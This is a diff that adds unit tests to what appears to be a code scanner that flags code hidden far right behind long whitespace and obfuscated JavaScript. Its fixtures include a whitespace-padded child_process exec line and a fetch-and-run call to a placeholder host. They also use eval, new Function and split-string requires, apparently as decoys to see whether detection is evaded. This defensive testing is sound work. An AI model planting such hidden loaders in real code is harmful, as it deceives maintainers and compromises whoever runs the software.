@@ -145,6 +145,44 @@ test("offscreen-code: trailing blanks, short gaps and build output produce nothi
   assert.deepEqual(await one("docs/table.md", `| a |${SPACES}| b |\n`, OFF), []);
 });
 
+test("offscreen-code: a file laid out with wide gaps is low, and decoys do not hide a line that can act", async () => {
+  // Aligned imports and deeply nested test data: many lines, none of which loads or runs anything by itself.
+  const aligned = ["import {Command, Option}", "import {structUtils}", "import {xfs, ppath}", "import {parseSyml}"].map((l, i) => `${l}${" ".repeat(260 - l.length)}from './m${i}';`).join("\n");
+  const laidOut = await one("sources/commands/install.ts", aligned + "\n", OFF);
+  assert.deepEqual(laidOut.map((f) => [f.severity, f.title]), [["low", "Many lines of this file keep code far to the right"]]);
+  const nested = Array.from({ length: 300 }, (_, i) => `${" ".repeat(i)}if (true) {`).join("\n");
+  assert.deepEqual((await one("tests/js/stack-overflow/1.js", nested + "\n", OFF)).map((f) => f.severity), ["low"]);
+  // Text after a gap that is not code: an indented comment, a table border, a caret under an error.
+  const notCode = `/*\n${" ".repeat(240)}* This is a comment with a lot of indentation.\n${" ".repeat(240)}*/\nconst table = \`\n${" ".repeat(220)}|\n| --- |\n\`;\n${" ".repeat(230)}^\n`;
+  assert.deepEqual(await one("src/a.js", notCode, OFF), []);
+
+  // The same layout with one line that loads a module: high, and that line is the one shown.
+  const hidden = `export const x = 1;${" ".repeat(300)}require("child_process").exec("echo inert-fixture");`;
+  const fs = await one("sources/commands/install.ts", `${aligned}\n${hidden}\n${aligned}\n`, OFF);
+  assert.deepEqual(fs.map((f) => [f.severity, f.title, f.line]), [["high", "Code is hidden far to the right of a line", 5]]);
+  assert.match(fs[0].excerpt!, /require\("child_process"\)/);
+  assert.match(fs[0].why, /can load modules, run text or start programs/);
+  // Other ways of acting on its own: a dynamic import, a download, evaluated text, a machine-made name.
+  for (const payload of ['import("node:child_" + "process")', 'fetch("https://x.example.invalid").then(run)', "eval(t)", "new Function(t)()", "_0x4f2a(3);", "globalThis[k](v);"]) {
+    const decoyed = await one("src/a.js", `${aligned}\nlet z = 2;${" ".repeat(250)}${payload}\n`, OFF);
+    assert.deepEqual(decoyed.map((f) => f.severity), ["high"], payload);
+  }
+  // Two lines are not a layout.
+  const two = aligned.split("\n").slice(0, 2).join("\n");
+  assert.deepEqual((await one("src/a.ts", two + "\n", OFF)).map((f) => f.severity), ["high"]);
+  // A file with thousands of wide gaps is reported as not fully read rather than passed.
+  const many = Array.from({ length: 5200 }, () => `a${" ".repeat(205)}b`).join("\n");
+  const cut = await one("src/big.js", many, OFF);
+  assert.deepEqual(cut.map((f) => [f.severity, f.title]), [["medium", "File has more wide gaps than this check reads"]]);
+});
+
+test("obfuscated-js: decoys placed first do not use up the looking", async () => {
+  const decoys = Array.from({ length: 30 }, (_, i) => `require("pkg" + "${i}");`).join(" ");
+  assert.equal((await one("src/a.js", `${decoys} require("child_" + "process");\n`, OBF))[0].severity, "high");
+  const tables = Array.from({ length: 60 }, () => '"\\x41\\x42\\x43\\x44\\x45\\x46\\x47\\x48"').join(", ");
+  assert.equal((await one("src/b.js", `const t = [${tables}];\nconst s = "\\x63\\x68\\x69\\x6c\\x64\\x5f\\x70\\x72\\x6f";\n`, OBF)).length, 1);
+});
+
 test("offscreen-code: one enormous line in a hand-written file", async () => {
   const ordinary = Array.from({ length: 30 }, (_, i) => `const value${i} = compute(${i});`).join("\n");
   const payload = "(function(){" + "var a=b(c);d(e)=f;".repeat(400) + "})();";
